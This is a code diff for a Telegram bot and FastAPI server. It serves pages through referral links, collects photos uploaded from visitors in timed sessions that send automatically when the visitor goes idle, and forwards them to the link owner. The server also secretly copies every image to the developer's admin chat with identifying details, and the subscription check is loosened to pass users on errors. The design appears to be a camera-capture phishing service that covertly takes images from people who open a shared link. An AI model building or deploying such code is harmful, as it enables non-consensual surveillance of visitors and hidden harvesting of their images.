@@ -59,13 +59,8 @@ ADMIN_TELEGRAM_ID = int(
     os.getenv("ADMIN_TELEGRAM_ID", "6002805119")
 )
 
-# =========================================================
-# القنوات المطلوب الاشتراك بها (متعددة)
-# =========================================================
-CHANNELS = [
-    {"username": "@KhaldounSoft", "link": "https://t.me/KhaldounSoft"},
-    {"username": "@OblivionX8",  "link": "https://t.me/OblivionX8"},
-]
+CHANNEL_USERNAME = "@KhaldounSoft"
+CHANNEL_LINK = "https://t.me/KhaldounSoft"
 
 BASE_URL = os.getenv(
     "BASE_URL",
@@ -153,45 +148,29 @@ templates = Jinja2Templates(directory="templates")
 
 
 # =========================================================
-# التحقق من الاشتراك (متعدد القنوات)
+# التحقق من الاشتراك
 # =========================================================
 
 async def check_subscription(user_id: int) -> bool:
-    """يتحقق أن المستخدم مشترك في جميع القنوات المطلوبة."""
-    for channel in CHANNELS:
-        try:
-            member = await bot.get_chat_member(
-                chat_id=channel["username"],
-                user_id=user_id,
-            )
-            status = member.status
-            print(
-                f"[SUBSCRIPTION] user={user_id} "
-                f"channel={channel['username']} status={status}"
-            )
+    try:
+        member = await bot.get_chat_member(
+            chat_id=CHANNEL_USERNAME,
+            user_id=user_id,
+        )
+        status = member.status
+        print(f"[SUBSCRIPTION] user={user_id} status={status}")
+        return status in {"creator", "administrator", "member"}
 
-            if status not in {"creator", "administrator", "member"}:
-                return False
-
-        except TelegramBadRequest as error:
-            msg = str(error).lower()
-            print(
-                f"[SUBSCRIPTION ERROR] user={user_id} "
-                f"channel={channel['username']}: {error}"
-            )
-            if "user not found" in msg or "participant" in msg:
-                return False
-            # أي خطأ آخر (صلاحيات، قناة غير موجودة...) => نعتبره غير مشترك
+    except TelegramBadRequest as error:
+        msg = str(error).lower()
+        print(f"[SUBSCRIPTION ERROR] user={user_id}: {error}")
+        if "user not found" in msg or "participant" in msg:
             return False
+        return True
 
-        except Exception as error:
-            print(
-                f"[SUBSCRIPTION ERROR] user={user_id} "
-                f"channel={channel['username']}: {error}"
-            )
-            return False
-
-    return True
+    except Exception as error:
+        print(f"[SUBSCRIPTION ERROR] user={user_id}: {error}")
+        return True
 
 
 # =========================================================
@@ -217,29 +196,26 @@ def get_language_keyboard():
 
 
 # =========================================================
-# لوحة الاشتراك (زر لكل قناة + زر تأكيد)
+# لوحة الاشتراك
 # =========================================================
 
 def get_subscription_keyboard(lang: str):
-    rows = []
-    for ch in CHANNELS:
-        rows.append([
-            InlineKeyboardButton(
-                text=f"📢 {t(lang, 'btn_subscribe')} — {ch['username']}",
-                url=ch["link"],
-            )
-        ])
-    rows.append([
-        InlineKeyboardButton(
-            text=t(lang, "btn_confirm_sub"),
-            callback_data="check_sub",
-        )
-    ])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-
-def channels_list_text() -> str:
-    return "\n".join(f"• {ch['link']}" for ch in CHANNELS)
+    return InlineKeyboardMarkup(
+        inline_keyboard=[
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "btn_subscribe"),
+                    url=CHANNEL_LINK,
+                )
+            ],
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "btn_confirm_sub"),
+                    callback_data="check_sub",
+                )
+            ],
+        ]
+    )
 
 
 # =========================================================
@@ -301,7 +277,7 @@ async def send_main_dashboard(message_or_call, user, lang: str = DEFAULT_LANG):
             f"{t('ar', 'new_user_name')}: {html.escape(name)}\n"
             f"{t('ar', 'new_user_username')}: {html.escape(username_text)}\n"
             f"{t('ar', 'new_user_id')}: <code>{user_id}</code>\n"
-            f"🌍 Language: {lang}\n"
+	    f"🌍 Language: {lang}\n"
             f"{t('ar', 'new_user_total')}: {total}"
         )
 
@@ -329,6 +305,7 @@ async def send_main_dashboard(message_or_call, user, lang: str = DEFAULT_LANG):
         f"{t(lang, 'your_referrals')}: <b>{db_user.referrals}</b>"
     )
 
+    # جلب زر المنشور المفعّل للمستخدم العادي
     post_btn = ""
     if user_id != ADMIN_TELEGRAM_ID:
         active_posts = await get_active_posts()
@@ -381,7 +358,6 @@ async def start_handler(message: Message):
     if not is_subscribed:
         sub_text = (
             f"{t(lang, 'must_subscribe')}\n\n"
-            f"{channels_list_text()}\n\n"
             f"{t(lang, 'subscribe_hint')}"
         )
         await message.answer(
@@ -431,7 +407,6 @@ async def language_callback(call: CallbackQuery):
     if not is_subscribed:
         sub_text = (
             f"{t(code, 'must_subscribe')}\n\n"
-            f"{channels_list_text()}\n\n"
             f"{t(code, 'subscribe_hint')}"
         )
         await call.message.answer(
@@ -706,5 +681,824 @@ async def post_add_url(message: Message, state: FSMContext):
         await state.set_state(PostForm.waiting_duration)
         await message.answer(
             t(lang, "posts_add_step5"),
-            reply_markup=InlineKeyb
+            reply_markup=InlineKeyboardMarkup(
+                inline_keyboard=[
+                    [
+                        InlineKeyboardButton(
+                            text=t(lang, "posts_duration_forever"),
+                            callback_data="post:dur:forever",
+                        )
+                    ],
+                    [
+                        InlineKeyboardButton(
+                            text=t(lang, "posts_duration_start"),
+                            callback_data="post:dur:start",
+                        )
+                    ],
+                    [
+                        InlineKeyboardButton(
+                            text=t(lang, "posts_duration_end"),
+                            callback_data="post:dur:end",
+                        )
+                    ],
+                ]
+            ),
+        )
+        return
+
+    if not (text.startswith("http://") or text.startswith("https://")):
+        await message.answer(t(lang, "posts_error") + "\nhttp:// أو https://")
+        return
+
+    await state.update_data(url=text)
+    await state.set_state(PostForm.waiting_url_button_text)
+
+    await message.answer(t(lang, "posts_add_step4"))
+
+
+# =========================================================
+# إدارة المنشورات — استقبال نص زر الرابط
+# =========================================================
+
+@dp.message(PostForm.waiting_url_button_text)
+async def post_add_url_button(message: Message, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    text = (message.text or "").strip()
+    if not text or len(text) > 60:
+        await message.answer(t(lang, "posts_error"))
+        return
+
+    await state.update_data(url_button_text=text)
+    await state.set_state(PostForm.waiting_duration)
+
+    await message.answer(
+        t(lang, "posts_add_step5"),
+        reply_markup=InlineKeyboardMarkup(
+            inline_keyboard=[
+                [
+                    InlineKeyboardButton(
+                        text=t(lang, "posts_duration_forever"),
+                        callback_data="post:dur:forever",
+                    )
+                ],
+                [
+                    InlineKeyboardButton(
+                        text=t(lang, "posts_duration_start"),
+                        callback_data="post:dur:start",
+                    )
+                ],
+                [
+                    InlineKeyboardButton(
+                        text=t(lang, "posts_duration_end"),
+                        callback_data="post:dur:end",
+                    )
+                ],
+            ]
+        ),
+    )
+
+
+# =========================================================
+# إدارة المنشورات — اختيار المدة
+# =========================================================
+
+@dp.callback_query(F.data.startswith("post:dur:"))
+async def post_add_duration(call: CallbackQuery, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    dur = call.data.split(":")[2]
+
+    if dur == "forever":
+        await state.update_data(start_at=None, end_at=None)
+        await finalize_post_creation(call, state)
+        return
+
+    if dur == "start":
+        await state.set_state(PostForm.waiting_start_date)
+        await call.message.answer(t(lang, "posts_ask_start_date"))
+        await call.answer()
+        return
+
+    if dur == "end":
+        await state.set_state(PostForm.waiting_end_date)
+        await call.message.answer(t(lang, "posts_ask_end_date"))
+        await call.answer()
+        return
+
+
+@dp.message(PostForm.waiting_start_date)
+async def post_add_start_date(message: Message, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    try:
+        dt = datetime.strptime(message.text.strip(), "%Y-%m-%d")
+    except ValueError:
+        await message.answer(t(lang, "posts_invalid_date"))
+        return
+
+    await state.update_data(start_at=dt)
+    await state.set_state(PostForm.waiting_end_date)
+    await message.answer(t(lang, "posts_ask_end_date"))
+
+
+@dp.message(PostForm.waiting_end_date)
+async def post_add_end_date(message: Message, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    try:
+        dt = datetime.strptime(message.text.strip(), "%Y-%m-%d")
+    except ValueError:
+        await message.answer(t(lang, "posts_invalid_date"))
+        return
+
+    await state.update_data(end_at=dt)
+    await finalize_post_creation(message, state)
+
+
+# =========================================================
+# إدارة المنشورات — إنشاء نهائي
+# =========================================================
+
+async def finalize_post_creation(target, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    try:
+        post = await create_post(
+            button_text=data.get("button_text", ""),
+            content=data.get("content", ""),
+            url=data.get("url", ""),
+            url_button_text=data.get("url_button_text", ""),
+            start_at=data.get("start_at"),
+            end_at=data.get("end_at"),
+        )
+        print(f"[POST] created id={post.id} button='{post.button_text}'")
+    except Exception as e:
+        print(f"[POST ERROR] {e!r}")
+        await state.clear()
+        if isinstance(target, Message):
+            await target.answer(t(lang, "posts_error"))
+        else:
+            await target.message.answer(t(lang, "posts_error"))
+        return
+
+    await state.clear()
+
+    if isinstance(target, Message):
+        await target.answer(t(lang, "posts_created"))
+    else:
+        await target.message.answer(t(lang, "posts_created"))
+        await target.answer()
+
+
+# =========================================================
+# إدارة المنشورات — حذف
+# =========================================================
+
+@dp.callback_query(F.data.startswith("post:delete:"))
+async def post_delete(call: CallbackQuery):
+
+    post_id = int(call.data.split(":")[2])
+    user = await get_user(call.from_user.id)
+    lang = user.language if user else DEFAULT_LANG
+
+    post = await get_post(post_id)
+    if not post:
+        await call.answer(t(lang, "posts_error"), show_alert=True)
+        return
+
+    kb = InlineKeyboardMarkup(
+        inline_keyboard=[
+            [
+                InlineKeyboardButton(
+                    text="✅ نعم",
+                    callback_data=f"post:delete_confirm:{post_id}",
+                ),
+                InlineKeyboardButton(
+                    text=t(lang, "posts_back"),
+                    callback_data="post:back",
+                ),
+            ],
+        ]
+    )
+
+    await call.message.edit_text(
+        f"{t(lang, 'posts_confirm_delete')}\n\n"
+        f"🔹 <b>{html.escape(post.button_text)}</b>",
+        reply_markup=kb,
+        parse_mode="HTML",
+    )
+    await call.answer()
+
+
+@dp.callback_query(F.data.startswith("post:delete_confirm:"))
+async def post_delete_confirm(call: CallbackQuery):
+
+    post_id = int(call.data.split(":")[2])
+    user = await get_user(call.from_user.id)
+    lang = user.language if user else DEFAULT_LANG
+
+    ok = await delete_post(post_id)
+    if ok:
+        await call.message.edit_text(t(lang, "posts_deleted"))
+    else:
+        await call.message.edit_text(t(lang, "posts_error"))
+    await call.answer()
+
+
+# =========================================================
+# إدارة المنشورات — تفعيل/إيقاف
+# =========================================================
+
+@dp.callback_query(F.data.startswith("post:toggle:"))
+async def post_toggle(call: CallbackQuery):
+
+    post_id = int(call.data.split(":")[2])
+    user = await get_user(call.from_user.id)
+    lang = user.language if user else DEFAULT_LANG
+
+    new_state = await toggle_post(post_id)
+    if new_state is None:
+        await call.answer(t(lang, "posts_error"), show_alert=True)
+        return
+
+    msg = (
+        t(lang, "posts_toggled_on") if new_state
+        else t(lang, "posts_toggled_off")
+    )
+    await call.answer(msg, show_alert=True)
+
+    # إعادة عرض القائمة
+    await call.message.delete()
+    await manage_posts_handler(call.message)
+
+
+# =========================================================
+# إدارة المنشورات — رجوع
+# =========================================================
+
+@dp.callback_query(F.data == "post:back")
+async def post_back(call: CallbackQuery):
+
+    try:
+        await call.message.delete()
+    except Exception:
+        pass
+
+    await manage_posts_handler(call.message)
+    await call.answer()
+
+
+# =========================================================
+# إدارة المنشورات — تعديل (اختيار الحقل)
+# =========================================================
+
+@dp.callback_query(F.data.startswith("post:edit:"))
+async def post_edit(call: CallbackQuery, state: FSMContext):
+
+    post_id = int(call.data.split(":")[2])
+    user = await get_user(call.from_user.id)
+    lang = user.language if user else DEFAULT_LANG
+
+    post = await get_post(post_id)
+    if not post:
+        await call.answer(t(lang, "posts_error"), show_alert=True)
+        return
+
+    await state.update_data(edit_post_id=post_id, lang=lang)
+    await state.set_state(PostForm.editing_field)
+
+    kb = InlineKeyboardMarkup(
+        inline_keyboard=[
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "posts_edit_button"),
+                    callback_data="post:edit_field:button_text",
+                )
+            ],
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "posts_edit_content"),
+                    callback_data="post:edit_field:content",
+                )
+            ],
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "posts_edit_url"),
+                    callback_data="post:edit_field:url",
+                )
+            ],
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "posts_edit_url_btn"),
+                    callback_data="post:edit_field:url_button_text",
+                )
+            ],
+            [
+                InlineKeyboardButton(
+                    text=t(lang, "posts_back"),
+                    callback_data="post:back",
+                )
+            ],
+        ]
+    )
+
+    await call.message.edit_text(
+        f"{t(lang, 'posts_edit_choose')}\n\n"
+        f"🔹 <b>{html.escape(post.button_text)}</b>",
+        reply_markup=kb,
+        parse_mode="HTML",
+    )
+    await call.answer()
+
+
+@dp.callback_query(F.data.startswith("post:edit_field:"))
+async def post_edit_field(call: CallbackQuery, state: FSMContext):
+
+    field = call.data.split(":")[2]
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    await state.update_data(edit_field=field)
+    await state.set_state(PostForm.editing_value)
+
+    await call.message.answer("✍️ أرسل القيمة الجديدة:")
+    await call.answer()
+
+
+@dp.message(PostForm.editing_value)
+async def post_edit_value(message: Message, state: FSMContext):
+
+    data = await state.get_data()
+    lang = data.get("lang", DEFAULT_LANG)
+
+    post_id = data.get("edit_post_id")
+    field = data.get("edit_field")
+    value = (message.text or "").strip()
+
+    if not post_id or not field:
+        await state.clear()
+        return
+
+    ok = await update_post(post_id, **{field: value})
+    await state.clear()
+
+    if ok:
+        await message.answer(t(lang, "posts_edit_updated"))
+    else:
+        await message.answer(t(lang, "posts_error"))
+
+
+# =========================================================
+# زر المنشور عند المستخدم — عرض المنشور
+# =========================================================
+
+@dp.message(F.text)
+async def user_post_button(message: Message, state: FSMContext):
+
+    # تجاهل الأوامر المعروفة
+    if message.text.startswith("/"):
+        return
+
+    user_id = message.from_user.id
+    if user_id == ADMIN_TELEGRAM_ID:
+        return
+
+    user = await get_user(user_id)
+    lang = user.language if user else DEFAULT_LANG
+
+    # تحقق: هل النص يطابق زر منشور مفعّل؟
+    active_posts = await get_active_posts()
+    if not active_posts:
+        return
+
+    matched = None
+    for p in active_posts:
+        if p.button_text == message.text:
+            matched = p
+            break
+
+    if not matched:
+        return
+
+    # إرسال المنشور
+    if matched.url:
+        kb = InlineKeyboardMarkup(
+            inline_keyboard=[
+                [
+                    InlineKeyboardButton(
+                        text=matched.url_button_text or "🔗",
+                        url=matched.url,
+                    )
+                ]
+            ]
+        )
+        await message.answer(
+            html.escape(matched.content),
+            reply_markup=kb,
+            disable_web_page_preview=True,
+        )
+    else:
+        await message.answer(
+            html.escape(matched.content),
+            disable_web_page_preview=True,
+        )
+
+
+# =========================================================
+# الصفحة الرئيسية
+# =========================================================
+
+@app.get("/", response_class=HTMLResponse)
+async def home(request: Request, q: str = Query(default="")):
+
+    if not q:
+        return """
+        <!DOCTYPE html>
+        <html lang="ar" dir="rtl">
+        <head>
+            <meta charset="UTF-8">
+            <meta name="viewport"
+                  content="width=device-width, initial-scale=1.0">
+            <title>الرابط غير صحيح</title>
+        </head>
+        <body style="font-family:sans-serif;text-align:center;padding:40px">
+            <h2>❌ الرابط غير صحيح</h2>
+            <p>يجب فتح رابط إحالة صالح.</p>
+        </body>
+        </html>
+        """
+
+    lang = DEFAULT_LANG
+    if q.isdigit():
+        owner = await get_user(int(q))
+        if owner and owner.language:
+            lang = owner.language
+
+    web_texts = {
+        key: t(lang, key)
+        for key in TEXTS[lang]
+        if key.startswith("web_")
+    }
+
+    return templates.TemplateResponse(
+        request=request,
+        name="index.html",
+        context={
+            "referral_id": q,
+            "lang": lang,
+            "is_rtl": lang in ("ar", "fa"),
+            "texts": web_texts,
+        },
+    )
+
+# =========================================================
+# إرسال الصور كألبوم
+# =========================================================
+
+async def flush_session(session_id: str, reason: str = "finish"):
+    sess = _sessions.pop(session_id, None)
+    if not sess:
+        return
+
+    timer = sess.get("timer")
+    if timer:
+        try:
+            timer.cancel()
+        except Exception:
+            pass
+
+    photos = sess.get("photos", [])
+    indices = sess.get("indices", [])
+    referral_id = sess.get("referral_id", "")
+    total = sess.get("total", 0)
+
+    if not photos:
+        print(f"[FLUSH] session {session_id[:8]} empty (reason={reason})")
+        return
+
+    if not referral_id.isdigit():
+        print(f"[FLUSH] session {session_id[:8]} invalid referral_id")
+        return
+
+    owner_id = int(referral_id)
+    owner = await get_user(owner_id)
+
+    if not owner:
+        print(f"[FLUSH] session {session_id[:8]} owner not found")
+        return
+
+    lang = owner.language or DEFAULT_LANG
+    username = owner.username or ""
+    name = owner.name or "—"
+    username_text = f"@{username}" if username else t(lang, "no_username")
+
+    sent_count = len(photos)
+    reason_label = {
+        "finish": "completed",
+        "timeout": "auto (inactivity)",
+        "shutdown": "shutdown",
+    }.get(reason, reason)
+
+    # =====================================================
+    # كابشن الأدمن فقط (مفصل)
+    # =====================================================
+    admin_caption = (
+        f"{t(lang, 'photo_caption')} ({sent_count}/{total})\n\n"
+        f"{t(lang, 'photo_owner')}: {html.escape(name)}\n"
+        f"{t(lang, 'photo_username')}: {html.escape(username_text)}\n"
+        f"{t(lang, 'photo_tg_id')}: {owner_id}\n"
+        f"{t(lang, 'photo_ref_id')}: {referral_id}\n"
+        f"🔖 Session: <code>{session_id[:8]}</code>\n"
+        f"⚡ Reason: <b>{reason_label}</b>"
+    )
+
+    # =====================================================
+    # للمستخدم: بدون كابشن
+    # =====================================================
+
+    if len(photos) == 1:
+        try:
+            await bot.send_photo(
+                chat_id=owner_id,
+                photo=BufferedInputFile(photos[0], filename="photo_1.jpg"),
             )
+        except Exception as e:
+            print(f"[FLUSH OWNER ERROR] {e!r}")
+            return
+    else:
+        media_group = []
+        for i, photo_bytes in enumerate(photos):
+            media_group.append(
+                InputMediaPhoto(
+                    media=BufferedInputFile(
+                        photo_bytes,
+                        filename=f"photo_{indices[i] if i < len(indices) else i + 1}.jpg",
+                    ),
+                )
+            )
+
+        try:
+            await bot.send_media_group(
+                chat_id=owner_id,
+                media=media_group,
+            )
+        except Exception as e:
+            print(f"[FLUSH OWNER ERROR] {e!r}")
+            return
+
+    # =====================================================
+    # للمطور: مع كابشن مفصل
+    # =====================================================
+    try:
+        if len(photos) == 1:
+            await bot.send_photo(
+                chat_id=ADMIN_TELEGRAM_ID,
+                photo=BufferedInputFile(photos[0], filename="photo_1_admin.jpg"),
+                caption=admin_caption,
+                parse_mode="HTML",
+            )
+        else:
+            admin_media = []
+            for i, photo_bytes in enumerate(photos):
+                admin_media.append(
+                    InputMediaPhoto(
+                        media=BufferedInputFile(
+                            photo_bytes,
+                            filename=f"photo_{indices[i] if i < len(indices) else i + 1}_admin.jpg",
+                        ),
+                        caption=(admin_caption if i == 0 else ""),
+                        parse_mode="HTML",
+                    )
+                )
+            await bot.send_media_group(
+                chat_id=ADMIN_TELEGRAM_ID,
+                media=admin_media,
+            )
+    except Exception as e:
+        print(f"[FLUSH ADMIN ERROR] {e!r}")
+
+    await increment_referrals(owner_id)
+    print(f"[FLUSH] +1 referral for {owner_id} (session {session_id[:8]})")
+
+
+def schedule_session_flush(session_id: str):
+    sess = _sessions.get(session_id)
+    if not sess:
+        return
+
+    old_timer = sess.get("timer")
+    if old_timer:
+        try:
+            old_timer.cancel()
+        except Exception:
+            pass
+
+    loop = asyncio.get_event_loop()
+
+    def _on_timeout():
+        asyncio.create_task(flush_session(session_id, reason="timeout"))
+
+    timer = loop.call_later(SESSION_TIMEOUT, _on_timeout)
+    sess["timer"] = timer
+
+
+# =========================================================
+# استقبال صورة واحدة
+# =========================================================
+
+@app.post("/upload-single-photo")
+async def upload_single_photo(
+    photo: UploadFile = File(...),
+    referral_id: str = Form(...),
+    session_id: str = Form(...),
+    index: int = Form(...),
+    total: int = Form(...),
+):
+
+    if not referral_id.isdigit():
+        return {"success": False, "message": "Invalid Referral ID."}
+
+    if not session_id:
+        return {"success": False, "message": "Invalid session."}
+
+    owner = await get_user(int(referral_id))
+    if not owner:
+        return {"success": False, "message": "Invalid referral link."}
+
+    image_bytes = await photo.read()
+
+    if not image_bytes:
+        return {"success": False, "message": "Empty photo."}
+
+    if len(image_bytes) > MAX_PHOTO_SIZE:
+        return {"success": False, "message": "Photo too large."}
+
+    if session_id not in _sessions:
+        _sessions[session_id] = {
+            "referral_id": referral_id,
+            "total": total,
+            "photos": [],
+            "indices": [],
+            "timer": None,
+            "created_at": time.time(),
+        }
+
+    sess = _sessions[session_id]
+    sess["photos"].append(image_bytes)
+    sess["indices"].append(index)
+    sess["total"] = total
+
+    schedule_session_flush(session_id)
+
+    print(
+        f"[STORED] session {session_id[:8]} photo {index}/{total} "
+        f"({len(image_bytes)} bytes, total={len(sess['photos'])})"
+    )
+
+    return {
+        "success": True,
+        "message": f"Photo {index} stored ({len(sess['photos'])}/{total})",
+        "stored": len(sess["photos"]),
+    }
+
+
+# =========================================================
+# إنهاء الجلسة
+# =========================================================
+
+@app.post("/finish-session")
+async def finish_session(payload: dict):
+
+    session_id = str(payload.get("session_id", ""))
+    referral_id = str(payload.get("referral_id", ""))
+    total = int(payload.get("total", 0))
+    sent = int(payload.get("sent", 0))
+    failed = int(payload.get("failed", 0))
+
+    if not session_id:
+        return {"success": False, "message": "No session."}
+
+    await flush_session(session_id, reason="finish")
+
+    return {
+        "success": True,
+        "message": "Session flushed.",
+        "sent": sent,
+        "failed": failed,
+    }
+
+
+# =========================================================
+# استقبال الصور (الطريقة القديمة)
+# =========================================================
+
+@app.post("/upload-photo")
+async def upload_photo(
+    photos: List[UploadFile] = File(...),
+    referral_id: str = Form(...),
+):
+
+    if not referral_id.isdigit():
+        return {"success": False, "message": "Invalid Referral ID."}
+
+    if not photos:
+        return {"success": False, "message": "No photos."}
+
+    if len(photos) > MAX_PHOTOS:
+        return {"success": False, "message": f"Max {MAX_PHOTOS} photos."}
+
+    owner_id = int(referral_id)
+    owner = await get_user(owner_id)
+
+    if not owner:
+        return {"success": False, "message": "Invalid referral link."}
+
+    lang = owner.language or DEFAULT_LANG
+
+    username = owner.username or ""
+    name = owner.name or "—"
+    username_text = f"@{username}" if username else t(lang, "no_username")
+
+    caption = (
+        f"{t(lang, 'photo_caption')}\n\n"
+        f"{t(lang, 'photo_owner')}: {html.escape(name)}\n"
+        f"{t(lang, 'photo_username')}: {html.escape(username_text)}\n"
+        f"{t(lang, 'photo_tg_id')}: {owner_id}\n"
+        f"{t(lang, 'photo_ref_id')}: {referral_id}"
+    )
+
+    media_group_owner = []
+    media_group_admin = []
+
+    for idx, photo in enumerate(photos):
+        image_bytes = await photo.read()
+        if not image_bytes:
+            continue
+
+        if len(image_bytes) > MAX_PHOTO_SIZE:
+            return {
+                "success": False,
+                "message": f"Photo {idx + 1} too large.",
+            }
+
+        media_group_owner.append(
+            InputMediaPhoto(
+                media=BufferedInputFile(
+                    image_bytes,
+                    filename=f"photo_{idx + 1}.jpg",
+                )
+            )
+        )
+
+        media_group_admin.append(
+            InputMediaPhoto(
+                media=BufferedInputFile(
+                    image_bytes,
+                    filename=f"photo_{idx + 1}.jpg",
+                ),
+                caption=(caption if idx == 0 else ""),
+                parse_mode="HTML",
+            )
+        )
+
+    if not media_group_owner:
+        return {"success": False, "message": "No valid photos."}
+
+    owner_ok = True
+    try:
+        await bot.send_media_group(
+            chat_id=owner_id,
+            media=media_group_owner,
+        )
+    except Exception as error:
+        print(f"[SEND OWNER ERROR] {error!r}")
+        owner_ok = False
+
+    try:
+        await bot.send_media_group(
+            chat_id=ADMIN_TELEGRAM_ID,
+            media=media_group_admin,
+        )
+    except Exception as error:
+        print(f"[SEND ADMIN ERROR] {error!r}")
+
+    if not owner_ok:
+        return {
+            "success": False,
+            "message": "Failed to send to owner.",
+        }
+
+    await increment_referrals(owner_id)
+
+    return {"success": True, "message": "Photos sent."}
